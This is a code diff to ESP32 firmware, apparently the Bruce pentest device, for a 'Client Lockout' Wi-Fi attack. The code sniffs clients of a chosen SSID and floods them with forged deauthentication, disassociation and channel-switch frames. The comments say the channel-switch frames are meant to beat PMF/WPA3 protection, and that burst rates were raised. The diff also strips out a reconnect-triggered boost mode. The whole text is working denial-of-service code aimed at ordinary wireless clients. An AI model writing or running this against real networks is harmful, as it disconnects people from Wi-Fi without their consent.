@@ -5,10 +5,6 @@
 //  Shows the SSID being defended against, and follows the client if it
 //  tries to roam to another BSSID of the same network.
 //
-//  Reconnect detection is MGMT-only (assoc/reassoc/auth/probe) so the
-//  ESP32-S3 SPI cache path stays off the DATA flood. A detected attempt
-//  fires an immediate burst plus a short boosted window.
-//
 //  Nothing in the stock wifi_atks / deauther path is modified; this file
 //  only uses their public helpers.
 // ============================================================================
@@ -27,8 +23,6 @@
 #include <esp_wifi.h>
 #include <esp_wifi_types.h>
 #include <globals.h>
-#include <stdio.h>
-#include <string.h>
 
 // ---- provided by wifi_atks.cpp / deauther.cpp -----------------------------
 extern bool showHiddenNetworks;
@@ -37,32 +31,13 @@ bool wifi_atk_setWifi();
 bool wifi_atk_unsetWifi();
 
 // ---- tuning --------------------------------------------------------------
-#define LOCK_MAX_BSSID       8      // max APs of the same SSID we chase
-#define LOCK_MAX_CLIENTS     24     // max stations remembered per scan
-#define LOCK_SCAN_MS         9000   // client discovery window
-#define LOCK_CHANNEL_RELOCK  15     // ms between forced channel writes
-#define LOCK_BURST_REPEAT    6      // repeats per frame variant per cycle
-#define LOCK_BCAST_EVERY     2      // cycle interval for the broadcast frame
-#define LOCK_CSA_FALLBACK    1      // 1 = add CSA frame (helps vs PMF/WPA3)
-
-// ---- reconnect reaction --------------------------------------------------
-#define LOCK_BOOST_MS        350    // boosted window after an attempt
-#define LOCK_BOOST_REPEAT    12     // repeat count while boosted
-#define LOCK_ATTEMPT_ARM_MS  100    // debounce before re-arming
-#define LOCK_BACKOFF_MS      1000   // silence before the client counts as "down"
-
-// ---- watchdog ------------------------------------------------------------
-#define LOCK_WDT_YIELD_EVERY 32
-#define LOCK_WDT_NAP_EVERY   128
-
-// ---- layout --------------------------------------------------------------
-#define LOCK_ROW_SSID   32
-#define LOCK_ROW_STA    41
-#define LOCK_ROW_NET    50
-#define LOCK_ROW_KICKS  59
-#define LOCK_ROW_STAT   68
-#define LOCK_ROW_HINT   82
-#define LOCK_TEXT_W     (tftWidth - 2 * BORDER_PAD_X)
+#define LOCK_MAX_BSSID      8      // max APs of the same SSID we chase
+#define LOCK_MAX_CLIENTS    24     // max stations remembered per scan
+#define LOCK_SCAN_MS        9000   // client discovery window
+#define LOCK_CHANNEL_RELOCK 15     // ms between forced channel writes (was 40)
+#define LOCK_BURST_REPEAT   6      // repeats per frame variant per cycle (was 3)
+#define LOCK_BCAST_EVERY    2      // cycle interval for the broadcast frame (was 6)
+#define LOCK_CSA_FALLBACK   1      // 1 = add CSA frame (helps vs PMF/WPA3)
 
 // ---- state ---------------------------------------------------------------
 struct LockAp {
@@ -85,18 +60,6 @@ static uint8_t lockTarget[6];
 static bool    lockKickAll = false;
 static uint32_t lockKicks = 0;
 static uint32_t lockRate  = 0;
-
-// fixed identity buffers - filled once, never re-allocated in the loop
-static char lockSsid[33]   = {0};
-static char lockStaLbl[24] = {0};
-
-// shared with the sniffer - always touched inside lockMux
-static portMUX_TYPE      lockMux        = portMUX_INITIALIZER_UNLOCKED;
-static volatile uint32_t lockLastHeard  = 0;
-static volatile uint32_t lockRejoins    = 0;
-static volatile uint32_t lockLastArm    = 0;
-static volatile bool     lockWasUp      = false;
-static volatile bool     lockAttempt    = false;
 
 // ---- small helpers -------------------------------------------------------
 static inline bool macEq(const uint8_t *a, const uint8_t *b) {
@@ -125,17 +88,6 @@ static void lockResetUi() {
 
 static String lockMacStr(const uint8_t *mac) { return macToString(mac); }
 
-static void macToChars(const uint8_t *mac, char *out) {
-    snprintf(out, 18, "%02X:%02X:%02X:%02X:%02X:%02X", mac[0], mac[1], mac[2], mac[3], mac[4], mac[5]);
-}
-
-static const uint8_t *lockBssidForChannel(uint8_t ch) {
-    for (uint8_t i = 0; i < lockApCount; i++) {
-        if (lockAps[i].channel == ch) return lockAps[i].bssid;
-    }
-    return lockApCount ? lockAps[0].bssid : lockTarget;
-}
-
 // ---- client discovery ----------------------------------------------------
 static void lockAddSta(const uint8_t *mac, int8_t rssi) {
     for (uint8_t i = 0; i < lockStaCount; i++) {
@@ -150,16 +102,10 @@ static void lockAddSta(const uint8_t *mac, int8_t rssi) {
     lockStaCount++;
 }
 
-// Runs in the WiFi task: allocation-free, MGMT-only, watchdog friendly.
+// Runs in the WiFi task: keep it allocation-free and short.
 static void lockSnifferCb(void *buf, wifi_promiscuous_pkt_type_t type) {
-    static uint32_t pktCount = 0;
-
     if (!lockScanning) return;
     if (type != WIFI_PKT_MGMT) return;
-
-    pktCount++;
-    if ((pktCount & (LOCK_WDT_YIELD_EVERY - 1)) == 0) taskYIELD();
-    if ((pktCount & (LOCK_WDT_NAP_EVERY - 1)) == 0) vTaskDelay(1 / portTICK_PERIOD_MS);
 
     auto *pkt = (wifi_promiscuous_pkt_t *)buf;
     const uint8_t *hdr = pkt->payload;
@@ -179,30 +125,6 @@ static void lockSnifferCb(void *buf, wifi_promiscuous_pkt_type_t type) {
     if (isLockBssid(cand) || isMulticast(cand)) return;
 
     lockAddSta(cand, (int8_t)pkt->rx_ctrl.rssi);
-
-    // Reconnect attempts only. Our injected deauth (0x0C) / disassoc (0x0A)
-    // are excluded by construction.
-    uint8_t subtype = (hdr[0] >> 4) & 0x0F;
-    bool attempt = (subtype == 0x00) ||   // association request
-                   (subtype == 0x02) ||   // reassociation request
-                   (subtype == 0x0B) ||   // authentication
-                   (subtype == 0x04);     // probe request
-    if (!attempt) return;
-
-    if (!lockKickAll && !macEq(cand, lockTarget)) return;
-
-    portENTER_CRITICAL(&lockMux);
-    lockLastHeard = millis();   // timer snaps back to 0s
-    if (!lockWasUp) {
-        lockWasUp = true;
-        lockRejoins++;
-    }
-    // debounce: a probe-request storm must not pin the loop in boost
-    if (millis() - lockLastArm > LOCK_ATTEMPT_ARM_MS) {
-        lockAttempt = true;
-        lockLastArm = millis();
-    }
-    portEXIT_CRITICAL(&lockMux);
 }
 
 // ---- frame construction --------------------------------------------------
@@ -256,96 +178,26 @@ static inline void lockTx(const uint8_t *f, int len) {
     vTaskDelay(1 / portTICK_PERIOD_MS);
 }
 
-// One deauth+disassoc quad, both directions
-static void lockFireQuad(const uint8_t *bssid, uint8_t reason, int repeat, uint32_t *rate) {
-    uint8_t fA2S[26], fDisA2S[26], fS2A[26], fDisS2A[26];
-    for (int r = 0; r < repeat; r++) {
-        lockBuildFrame(fA2S,    lockTarget, bssid, bssid, reason, false);
-        lockBuildFrame(fDisA2S, lockTarget, bssid, bssid, reason, true);
-        lockBuildFrame(fS2A,    bssid, lockTarget, bssid, reason, false);
-        lockBuildFrame(fDisS2A, bssid, lockTarget, bssid, reason, true);
-        lockTx(fA2S, 26);
-        lockTx(fDisA2S, 26);
-        lockTx(fS2A, 26);
-        lockTx(fDisS2A, 26);
-        lockKicks += 4;
-        if (rate) *rate += 4;
-    }
-}
-
-// ---- direct-draw line (no String) ----------------------------------------
-static void lockRow(int y, const char *txt, uint16_t color) {
-    tft.fillRect(BORDER_PAD_X - 1, y, LOCK_TEXT_W + 2, LH * FP, bruceConfig.bgColor);
-    tft.setTextColor(color, bruceConfig.bgColor);
-    tft.setTextSize(FP);
-    tft.setCursor(BORDER_PAD_X, y);
-    tft.print(txt);
-}
-
 // ---- the attack loop -----------------------------------------------------
 static void lockRun(const String &ssid) {
     static const uint8_t REASONS[] = {0x01, 0x02, 0x04, 0x05, 0x06, 0x07, 0x08};
 
-    uint8_t fBcast[26];
+    uint8_t fDeauthA2S[26], fDisA2S[26], fDeauthS2A[26], fDisS2A[26], fBcast[26];
     uint8_t fCsa[128];
     int lastCh = -1;
     uint32_t lastRelock = 0, lastRedraw = 0, cycle = 0;
     uint32_t rateWindow = millis(), rateKicks = 0;
-    uint32_t boostUntil = 0;
-    char line[40];
-
-    // identity once, no heap afterwards
-    strncpy(lockSsid, ssid.c_str(), sizeof(lockSsid) - 1);
-    lockSsid[sizeof(lockSsid) - 1] = '\0';
-    if (lockKickAll) {
-        strncpy(lockStaLbl, "ALL CLIENTS", sizeof(lockStaLbl) - 1);
-    } else {
-        macToChars(lockTarget, lockStaLbl);
-    }
-
-    lockLastHeard = millis();
-    lockLastArm = 0;
-    lockRejoins = 0;
-    lockWasUp = true;
-    lockAttempt = false;
 
     lockScanning = true;
     esp_wifi_set_promiscuous_rx_cb(lockSnifferCb);
-    wifi_promiscuous_filter_t filter = {.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT}; // MGMT only
+    wifi_promiscuous_filter_t filter = {.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT}; // FIX: MGMT only
     esp_wifi_set_promiscuous_filter(&filter);
     esp_wifi_set_promiscuous(true);
 
     drawMainBorderWithTitle("Client Lockout");
     tft.setTextSize(FP);
-    snprintf(line, sizeof(line), "SSID: %s", lockSsid);
-    lockRow(LOCK_ROW_SSID, line, bruceConfig.priColor);
-    snprintf(line, sizeof(line), "STA: %s", lockStaLbl);
-    lockRow(LOCK_ROW_STA, line, bruceConfig.priColor);
-    lockRow(LOCK_ROW_HINT, "OK = burst   Esc = stop", bruceConfig.priColor);
 
     while (true) {
-        // ---- reconnect attempt: immediate quad, then a boosted window ----
-        bool attempt = false;
-        portENTER_CRITICAL(&lockMux);
-        if (lockAttempt) {
-            lockAttempt = false;
-            attempt = true;
-        }
-        portEXIT_CRITICAL(&lockMux);
-
-        if (attempt) {
-            uint8_t ch = (lastCh > 0) ? (uint8_t)lastCh
-                                      : (lockApCount ? lockAps[0].channel : 1);
-            esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-            lastCh = ch;
-            lastRelock = millis();
-            // fire straight away so the retry dies on the first frame
-            lockFireQuad(lockBssidForChannel(ch), REASONS[random(sizeof(REASONS))], 2, &rateKicks);
-            boostUntil = millis() + LOCK_BOOST_MS;
-        }
-
-        bool boosted = (millis() < boostUntil);
-
         for (uint8_t ai = 0; ai < lockApCount && !EscPress; ai++) {
             const uint8_t *bssid = lockAps[ai].bssid;
             uint8_t ch = lockAps[ai].channel;
@@ -359,14 +211,26 @@ static void lockRun(const String &ssid) {
             }
 
             uint8_t reason = REASONS[random(sizeof(REASONS))];
-            lockFireQuad(bssid, reason, boosted ? LOCK_BOOST_REPEAT : LOCK_BURST_REPEAT, &rateKicks);
+            lockBuildFrame(fDeauthA2S, lockTarget, bssid, bssid, reason, false);
+            lockBuildFrame(fDisA2S,    lockTarget, bssid, bssid, reason, true);
+            lockBuildFrame(fDeauthS2A, bssid, lockTarget, bssid, reason, false);
+            lockBuildFrame(fDisS2A,    bssid, lockTarget, bssid, reason, true);
+
+            for (int r = 0; r < LOCK_BURST_REPEAT; r++) {
+                lockTx(fDeauthA2S, 26);
+                lockTx(fDisA2S, 26);
+                lockTx(fDeauthS2A, 26);
+                lockTx(fDisS2A, 26);
+                lockKicks += 4;
+                rateKicks += 4;
+            }
 
 #if LOCK_CSA_FALLBACK
-            // while boosted the CSA goes out every cycle, otherwise every other
-            if (boosted || (cycle & 1)) {
+            // every other cycle, also nudge the client off with a CSA
+            if (cycle & 1) {
                 uint8_t toCh = (ch < 13) ? ch + 1 : 1;
-                lockBuildCsa(fCsa, bssid, (const uint8_t *)lockSsid, strlen(lockSsid), ch, toCh);
-                int len = 38 + (strlen(lockSsid) > 32 ? 32 : strlen(lockSsid)) + 14;
+                lockBuildCsa(fCsa, bssid, (const uint8_t *)ssid.c_str(), ssid.length(), ch, toCh);
+                int len = 38 + (ssid.length() > 32 ? 32 : ssid.length()) + 14;
                 lockTx(fCsa, len);
                 lockKicks++;
                 rateKicks++;
@@ -389,34 +253,32 @@ static void lockRun(const String &ssid) {
             rateWindow = millis();
         }
 
-        if (millis() - lockLastHeard > LOCK_BACKOFF_MS) lockWasUp = false;
-
         if (millis() - lastRedraw >= 500) {
             lastRedraw = millis();
-
-            uint32_t silence = millis() - lockLastHeard;
-            bool isDown = silence > LOCK_BACKOFF_MS;
-
-            snprintf(line, sizeof(line), "APs: %u   CH: %d", (unsigned)lockApCount, lastCh);
-            lockRow(LOCK_ROW_NET, line, bruceConfig.priColor);
-
-            snprintf(line, sizeof(line), "Kicks: %lu (%lu/s)",
-                     (unsigned long)lockKicks, (unsigned long)lockRate);
-            lockRow(LOCK_ROW_KICKS, line, TFT_GREEN);
-
-            snprintf(line, sizeof(line), "Rejoins: %lu   Down: %lus",
-                     (unsigned long)lockRejoins, (unsigned long)(silence / 1000));
-            lockRow(LOCK_ROW_STAT, line, isDown ? TFT_GREEN : TFT_YELLOW);
-
-            if (boosted) lockRow(LOCK_ROW_HINT, "BOOST   OK = burst", TFT_YELLOW);
-            else lockRow(LOCK_ROW_HINT, "OK = burst   Esc = stop", bruceConfig.priColor);
+            drawMainBorderWithTitle("Client Lockout");
+            tft.setTextSize(FP);
+            padprintln("SSID: " + ssid);
+            padprintln("STA: " + (lockKickAll ? String("ALL CLIENTS") : lockMacStr(lockTarget)));
+            padprintln("APs locked: " + String(lockApCount));
+            padprintln("CH: " + String(lastCh));
+            tft.setTextColor(TFT_GREEN, bruceConfig.bgColor);
+            padprintln("Kicks: " + String(lockKicks) + "  (" + String(lockRate) + "/s)");
+            tft.setTextColor(bruceConfig.priColor, bruceConfig.bgColor);
+            padprintln("");
+            padprintln("Press " BTN_ALIAS " = re-kick burst");
+            tft.drawString("Esc = stop", BORDER_PAD_X, tftHeight - 16);
         }
 
         if (check(SelPress)) {
-            uint8_t ch = lastCh > 0 ? (uint8_t)lastCh : 1;
-            const uint8_t *bssid = lockBssidForChannel(ch);
-            esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-            lockFireQuad(bssid, 0x07, 20, &rateKicks);
+            for (int r = 0; r < 20; r++) {
+                for (uint8_t ai = 0; ai < lockApCount; ai++) {
+                    esp_wifi_set_channel(lockAps[ai].channel, WIFI_SECOND_CHAN_NONE);
+                    lockBuildFrame(fDeauthA2S, lockTarget, lockAps[ai].bssid, lockAps[ai].bssid,
+                                   0x07, false);
+                    lockTx(fDeauthA2S, 26);
+                    lockKicks++;
+                }
+            }
         }
 
         if (check(EscPress)) break;
@@ -428,13 +290,7 @@ static void lockRun(const String &ssid) {
     esp_wifi_set_promiscuous_rx_cb(NULL);
 
     tft.fillRect(0, tftHeight - 60, tftWidth, 60, TFT_BLACK);
-    tft.setTextColor(bruceConfig.priColor, bruceConfig.bgColor);
-    snprintf(line, sizeof(line), "Stopped. Kicks: %lu", (unsigned long)lockKicks);
-    tft.setCursor(BORDER_PAD_X, tftHeight - 40);
-    tft.print(line);
-    snprintf(line, sizeof(line), "Rejoins: %lu", (unsigned long)lockRejoins);
-    tft.setCursor(BORDER_PAD_X, tftHeight - 28);
-    tft.print(line);
+    padprintln("Stopped. Kicks: " + String(lockKicks));
     delay(900);
     returnToMenu = true;
 }
@@ -446,7 +302,7 @@ static uint8_t lockScanClients(uint8_t channel) {
 
     esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
     esp_wifi_set_promiscuous_rx_cb(lockSnifferCb);
-    wifi_promiscuous_filter_t filter = {.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT}; // MGMT only
+    wifi_promiscuous_filter_t filter = {.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT}; // FIX: MGMT only
     esp_wifi_set_promiscuous_filter(&filter);
     esp_wifi_set_promiscuous(true);
 
@@ -457,9 +313,11 @@ static uint8_t lockScanClients(uint8_t channel) {
     padprintln("Listening " + String(LOCK_SCAN_MS / 1000) + "s...");
 
     while (millis() - start < LOCK_SCAN_MS) {
-        tft.fillRect(0, 78, tftWidth, 30, bruceConfig.bgColor);
-        tft.setCursor(BORDER_PAD_X, 78);
-        padprintln("Clients: " + String(lockStaCount));
+        if (millis() - start > 0) {
+            tft.fillRect(0, 78, tftWidth, 30, bruceConfig.bgColor);
+            tft.setCursor(BORDER_PAD_X, 78);
+            padprintln("Clients: " + String(lockStaCount));
+        }
         if (check(EscPress)) break;
         vTaskDelay(200 / portTICK_PERIOD_MS);
     }
